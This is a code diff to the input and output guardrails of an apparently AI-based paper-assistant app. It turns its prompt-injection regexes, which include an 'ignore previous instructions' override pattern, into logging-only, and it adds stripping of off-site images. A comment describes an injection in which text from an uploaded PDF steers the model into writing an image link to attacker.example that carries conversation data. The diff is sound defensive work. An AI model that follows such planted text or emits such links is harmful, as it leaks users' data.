@@ -9,12 +9,15 @@ from __future__ import annotations
 
 import base64
 import binascii
+import logging
 import re
 from dataclasses import dataclass
 from typing import Any
 
 from app.config import Settings
 from app.infrastructure.observability import count
+
+logger = logging.getLogger(__name__)
 
 # Dangerous active HTML / script patterns to neutralize in model output.
 _DANGEROUS_HTML_RE = re.compile(
@@ -26,8 +29,12 @@ _DANGEROUS_HTML_RE = re.compile(
     r"|on(?:error|load|click|mouse\w+|focus|blur|submit|input)\s*="
 )
 
-# Prompt / secret exfiltration style patterns (heuristic, not moderation).
-_EXFIL_PATTERNS: list[tuple[re.Pattern[str], str]] = [
+# Prompt-injection heuristics. They are logged and counted, never blocking: measured on
+# this app they rejected ordinary questions ("show me how the [CLS] token is used") while
+# trivial rewordings got through. The system prompt holds no secrets and keys never
+# enter the model context, so a block buys little; the counts show attempts on the
+# dashboard.
+_INJECTION_PATTERNS: list[tuple[re.Pattern[str], str]] = [
     (
         re.compile(
             r"(?is)\b(?:ignore|disregard|forget)\b.{0,40}\b(?:previous|above|system)\b"
@@ -69,14 +76,22 @@ _EXFIL_PATTERNS: list[tuple[re.Pattern[str], str]] = [
         ),
         "Message requests system or secret material.",
     ),
-    (
-        re.compile(
-            r"(?is)\b(?:LLM_API_KEY|LUNA_API_KEY|EMBEDDING_API_KEY|DATABASE_URL|"
-            r"BIDPILOT_OPENAI_API_KEY)\b\s*[:=]"
-        ),
-        "Message contains credential assignment patterns.",
-    ),
 ]
+
+# Pasting credentials into a chat (they would be stored in history) is still rejected.
+_CREDENTIAL_ASSIGNMENT_RE = re.compile(
+    r"(?is)\b(?:LLM_API_KEY|LUNA_API_KEY|EMBEDDING_API_KEY|OPENAI_API_KEY|DATABASE_URL|"
+    r"LANGSMITH_API_KEY|BIDPILOT_OPENAI_API_KEY)\b\s*[:=]"
+)
+
+# Images that load from another site. Text from an uploaded PDF can steer the model into
+# writing ![](https://attacker.example/?q=<conversation data>); the browser would fetch
+# it and leak the data without a click. Inline data: images are kept.
+_REMOTE_MD_IMAGE_RE = re.compile(r"!\[([^\]\n]*)\]\(\s*<?\s*(?:[a-z][a-z0-9+.-]*:)?//[^)\n]*\)", re.I)
+_REFERENCE_MD_IMAGE_RE = re.compile(r"!\[([^\]\n]*)\]\[[^\]\n]*\]")
+_REMOTE_HTML_IMAGE_RE = re.compile(
+    r"<img\b[^>]*?\bsrc\s*=\s*['\"]?\s*(?:[a-z][a-z0-9+.-]*:)?//[^>]*>", re.I
+)
 
 _CONTROL_CHAR_RE = re.compile(r"[\x00-\x08\x0b\x0c\x0e-\x1f\x7f]")
 
@@ -107,6 +122,7 @@ class ValidatedAgentInput:
     message: str
     selected_papers: list[str]
     image: ValidatedImage | None = None
+    flags: tuple[str, ...] = ()
 
 
 def _secret_values(settings: Settings) -> list[str]:
@@ -160,9 +176,16 @@ def validate_agent_input(
             code="too_many_papers",
         )
 
-    for pattern, reason in _EXFIL_PATTERNS:
-        if pattern.search(text):
-            raise GuardrailError(reason, code="exfiltration_pattern")
+    if _CREDENTIAL_ASSIGNMENT_RE.search(text):
+        raise GuardrailError(
+            "Message contains credential assignment patterns.", code="credential_assignment"
+        )
+    flags = tuple(
+        dict.fromkeys(reason for pattern, reason in _INJECTION_PATTERNS if pattern.search(text))
+    )
+    if flags:
+        count("GuardrailFlags", dimensions={"Code": "prompt_injection_suspected"})
+        logger.info("Prompt-injection heuristic matched: %s", "; ".join(flags))
 
     # Also reject if the user pasted a live configured secret into the prompt.
     for secret in _secret_values(settings):
@@ -176,7 +199,7 @@ def validate_agent_input(
     if image_data_url:
         image = validate_image_data_url(image_data_url, settings=settings)
 
-    return ValidatedAgentInput(message=text, selected_papers=papers, image=image)
+    return ValidatedAgentInput(message=text, selected_papers=papers, image=image, flags=flags)
 
 
 def validate_image_data_url(data_url: str, *, settings: Settings) -> ValidatedImage:
@@ -230,11 +253,29 @@ def redact_secrets(text: str, settings: Settings) -> str:
     return out
 
 
+def _image_placeholder(match: re.Match[str]) -> str:
+    alt = (match.group(1) if match.re.groups else "").strip()
+    return f"[image removed: {alt}]" if alt else "[image removed]"
+
+
+def strip_remote_images(text: str) -> str:
+    """Replace images that would load from another site with a placeholder."""
+    if not text or "!" not in text and "<img" not in text.lower():
+        return text
+    text = _REMOTE_MD_IMAGE_RE.sub(_image_placeholder, text)
+    text = _REFERENCE_MD_IMAGE_RE.sub(_image_placeholder, text)
+    return _REMOTE_HTML_IMAGE_RE.sub("[image removed]", text)
+
+
 def sanitize_active_html(text: str) -> str:
-    """Neutralize dangerous active HTML/JS constructs; not a full HTML sanitizer."""
+    """Neutralize dangerous active HTML/JS constructs and off-site images.
+
+    Not a full HTML sanitizer: the browser also runs DOMPurify and a CSP.
+    """
     if not text:
         return text
-    cleaned = _DANGEROUS_HTML_RE.sub("[removed]", text)
+    cleaned = strip_remote_images(text)
+    cleaned = _DANGEROUS_HTML_RE.sub("[removed]", cleaned)
     # Also neutralize leftover event-handler attributes and javascript: URLs.
     cleaned = re.sub(r"(?i)\son[a-z]+\s*=\s*(['\"]).*?\1", "", cleaned)
     cleaned = re.sub(r"(?i)\son[a-z]+\s*=\s*[^\s>]+", "", cleaned)
